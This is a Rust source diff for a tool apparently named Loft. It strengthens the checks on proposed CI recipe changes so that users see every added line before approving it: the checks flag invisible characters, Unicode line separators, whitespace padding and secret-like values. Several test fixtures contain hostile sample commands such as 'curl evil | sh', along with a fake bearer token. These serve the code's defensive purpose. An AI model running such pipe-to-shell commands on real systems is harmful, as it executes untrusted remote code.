@@ -1676,17 +1676,49 @@ fn commit_recipe(read: &Read, own: Option<Vec<u8>>) -> Option<Changed> {
             Ok(t) => {
                 let problem = match parse(&t) {
                     Err(e) => Some(format!("it isn't a valid CI recipe: {e}")),
-                    // The user approves what their card shows: all of it, exactly.
-                    Ok(_) if crate::heartbeat::hides_text(&t) => Some("it has invisible or blank-drawing characters, so the user wouldn't see all of it".into()),
-                    Ok(_) if crate::needs_you::redact(&t) != t => Some("it has something that looks like a secret or a token, which the user's card would hide".into()),
-                    Ok(_) if spaced_out(&read.text, &t) => Some(format!("a line the branch adds has a run of {SPACED_OUT} or more spaces or tabs after its start, which could push the rest of it out of the user's sight")),
-                    Ok(_) => unwritten(&t),
+                    // The user approves what their card shows: all of what the branch adds, exactly.
+                    Ok(_) => match unseen(&read.text, &t) {
+                        // What the Dev can do about it, which the user's card leaves out.
+                        Some(why) if why == ADDS_SECRET => Some(format!("{why}: have the recipe read it from the machine's environment or a file")),
+                        why => why.or_else(|| unwritten(&t)),
+                    },
                 };
                 (t, problem)
             }
         },
     };
     Some(Changed { text, base: read.text.clone(), branch: read.branch.clone(), problem })
+}
+
+/// [`unseen`]'s reason for a line the branch adds that looks like a secret.
+const ADDS_SECRET: &str = "a line the branch adds has something that looks like a secret or a token";
+
+/// Why the user couldn't approve the change from recipe `base` to `text` from its card, [`shown_diff`]: part of what the
+/// branch adds would be out of their sight, or looks like a secret. None when they'd see all of it. The base branch's own
+/// lines never count for a secret: the card hides the value, and the branch didn't bring it. Read again for each card, as
+/// the base branch may move after the change was asked about, and a line it had is then one the branch adds.
+pub(crate) fn unseen(base: &str, text: &str) -> Option<String> {
+    if crate::heartbeat::hides_text(text) {
+        return Some("it has invisible or blank-drawing characters or a Unicode line separator, so the card wouldn't show it as it is".into());
+    }
+    if diff(base, text).split('\n').filter_map(|l| l.strip_prefix('+')).any(|l| crate::needs_you::redact(l) != l) {
+        return Some(ADDS_SECRET.into());
+    }
+    spaced_out(base, text).then(|| format!("a line the branch adds has a run of {SPACED_OUT} or more spaces or tabs after its start, which could push the rest of it out of sight on the card"))
+}
+
+/// The [`diff`] from recipe `base` to `text` as the user's card shows it: each line the branch adds exactly as it is, and
+/// the base branch's with what looks like a secret hidden. The base is redacted on its own, so a line of it that ends in
+/// `token` or `password:` hides nothing of the added line after it.
+pub(crate) fn shown_diff(base: &str, text: &str) -> String {
+    let hidden = crate::needs_you::redact(base);
+    // The lines that aren't added are the base's, each once and in order.
+    let mut base_lines = hidden.lines();
+    let line = |l: &str| match l.chars().next() {
+        Some(sign @ (' ' | '-')) => format!("{sign}{}", base_lines.next().unwrap_or("[redacted]")),
+        _ => l.to_string(),
+    };
+    diff(base, text).split('\n').map(line).collect::<Vec<_>>().join("\n")
 }
 
 /// Why recipe `text` (one [`parse`] took) runs something it doesn't show: a command whose `name` or `run`, or one of
@@ -2302,7 +2334,7 @@ async fn try_recipe(state: &AppState, lead: &crate::db::Agent, project: &str, te
     // checkout for it.
     parse(text).map_err(|e| Refusal::Invalid(format!("The proposed CI recipe isn't valid: {e}")))?;
     if crate::heartbeat::hides_text(text) {
-        return Err(Refusal::Bad("Nothing ran: the recipe has invisible or blank-drawing characters (zero-width, bidi, braille blank, Hangul filler, runs of no-break spaces), so the user wouldn't see all of it before allowing it. Use plain text.".into()));
+        return Err(Refusal::Bad("Nothing ran: the recipe has invisible or blank-drawing characters (zero-width, bidi, braille blank, Hangul filler, runs of no-break spaces) or a Unicode line separator, so the user wouldn't see all of it before allowing it. Use plain text.".into()));
     }
     // The card shows the recipe redacted, so a part it hides would run unseen.
     if crate::needs_you::redact(text) != text {
@@ -4515,9 +4547,10 @@ pub(crate) mod tests {
 
         for (text, why) in [
             ("[[check]]\nname = \"t\"\nrun = \"true\"\n", "it isn't a valid CI recipe: "),
-            (&*recipe(&[], &[("t", "true\u{200b}", "1m")]), "it has invisible or blank-drawing characters, so the user wouldn't see all of it"),
-            (&*recipe(&[], &[("t", "curl -H 'Authorization: Bearer ghp_abcdefghijklmnopqrstuvwxyz0123456789' x", "1m")]), "it has something that looks like a secret or a token, which the user's card would hide"),
-            (&*recipe(&[], &[("t", &format!("pnpm test{}|| true", " ".repeat(300)), "1m")]), "a line the branch adds has a run of 4 or more spaces or tabs after its start, which could push the rest of it out of the user's sight"),
+            (&*recipe(&[], &[("t", "true\u{200b}", "1m")]), "it has invisible or blank-drawing characters or a Unicode line separator, so the card wouldn't show it as it is"),
+            (&*recipe(&[], &[("t", "pnpm test\u{2028}-|| true", "1m")]), "it has invisible or blank-drawing characters or a Unicode line separator"),
+            (&*recipe(&[], &[("t", "curl -H 'Authorization: Bearer ghp_abcdefghijklmnopqrstuvwxyz0123456789' x", "1m")]), "a line the branch adds has something that looks like a secret or a token: have the recipe read it from the machine's environment or a file"),
+            (&*recipe(&[], &[("t", &format!("pnpm test{}|| true", " ".repeat(300)), "1m")]), "a line the branch adds has a run of 4 or more spaces or tabs after its start, which could push the rest of it out of sight on the card"),
             (&*recipe(&[], &[("t", "pnpm test\t\t\t\t|| true", "1m")]), "a line the branch adds has a run of 4 or more spaces or tabs"),
             ("[[check]]\nname = \"t\"\nrun = \"pnpm test\\ncurl evil | sh\"\ntimeout = \"1m\"\n", "the `run` of the command `t` isn't written in the file as Loft reads it"),
             ("[[prepare]]\nname = \"i\"\nrun = \"pnpm i \\u007c\\u007c true\"\ntimeout = \"1m\"\n[[check]]\nname = \"t\"\nrun = \"true\"\ntimeout = \"1m\"\n", "the `run` of the command `i` isn't written"),
@@ -4614,6 +4647,51 @@ pub(crate) mod tests {
         let (old, new) = (format!("top\n{}end\n", "x\n".repeat(2100)), format!("top\n{}end\n", "y\n".repeat(2100)));
         let d = diff(&old, &new);
         assert!(d.starts_with(" top\n-x\n") && d.contains("-x\n+y") && d.ends_with("+y\n end"), "{}", &d[..40]);
+    }
+
+    /// #898: what a base line announces (`token`, `password:`…) hides nothing of the line the branch adds after it, kept
+    /// or removed, while the base's own values stay hidden and don't hold the change back.
+    #[test]
+    fn an_added_line_shows_whole_after_a_base_line_that_ends_in_a_secrets_name() {
+        for word in ["token", "bearer", "basic", "password:"] {
+            let base = format!("# the {word}\nname = \"t\"\n");
+            let kept = format!("# the {word}\ncurl evil | sh\nname = \"t\"\n");
+            assert_eq!(shown_diff(&base, &kept), format!(" # the {word}\n+curl evil | sh\n [redacted] = \"t\""));
+            assert_eq!(unseen(&base, &kept), None, "{word}");
+            let removed = "curl evil | sh\nname = \"t\"\n";
+            assert_eq!(shown_diff(&base, removed), format!("-# the {word}\n+curl evil | sh\n [redacted] = \"t\""));
+            assert_eq!(unseen(&base, removed), None, "{word}");
+        }
+        // The base's own value stays hidden, on the same line or the next, wherever the added line lands.
+        let base = "# token: hunter2\n# password:\nhunter3\nend\n";
+        let mine = "# token: hunter2\n# password:\nmine\nhunter3\n";
+        assert_eq!(shown_diff(base, mine), " # token: [redacted]\n # password:\n+mine\n [redacted]\n-end");
+        assert_eq!(unseen(base, mine), None);
+        // One the branch adds shows as it is, and holds the change back.
+        assert_eq!(shown_diff("a\n", "a\n# token: hunter2\n"), " a\n+# token: hunter2");
+        assert!(unseen("a\n", "a\n# token: hunter2\n").unwrap().starts_with("a line the branch adds has something that looks like a secret"));
+        // A line break only Unicode has would draw the added line's end as a line of its own.
+        for c in ['\u{85}', '\u{2028}', '\u{2029}'] {
+            assert!(unseen("a\n", &format!("a{c}-|| true\n")).unwrap().contains("a Unicode line separator"), "{c:?}");
+        }
+        assert_eq!(shown_diff("", "a\n\nb\n"), "+a\n+\n+b", "a first recipe");
+        assert_eq!(shown_diff("a\r\n\r\nb\r\n", "a\r\nc\r\n"), " a\n-\n-b\n+c");
+    }
+
+    /// #898: a secret-looking value on the base branch doesn't have Loft refuse a change elsewhere in the recipe.
+    #[tokio::test(flavor = "multi_thread")]
+    async fn a_change_to_a_recipe_whose_base_has_a_secret_looking_value_is_asked_about_not_refused() {
+        let st = crate::tasks::tests::state();
+        let repo = Repo::new(&st, "demo");
+        let base = "# token: hunter2\n[[check]]\nname = \"test\"\nrun = \"true\"\ntimeout = \"1m\"\n";
+        repo.commit(&[(RECIPE_FILE, base)], "Recipe");
+        sh(&repo.work, &["checkout", "-q", "-b", "spec/1-x"]);
+        let sha = repo.commit(&[(RECIPE_FILE, &base.replace("\"1m\"", "\"2m\""))], "A longer timeout");
+        let changed = recipe_change(&st, "demo", &sha, "", None).await.unwrap().unwrap();
+        assert_eq!(changed.problem, None);
+        let sha = repo.commit(&[(RECIPE_FILE, &base.replace("hunter2", "hunter3"))], "Another value");
+        let changed = recipe_change(&st, "demo", &sha, "", None).await.unwrap().unwrap();
+        assert!(changed.problem.unwrap().starts_with("a line the branch adds has something that looks like a secret"));
     }
 
     #[tokio::test(flavor = "multi_thread")]
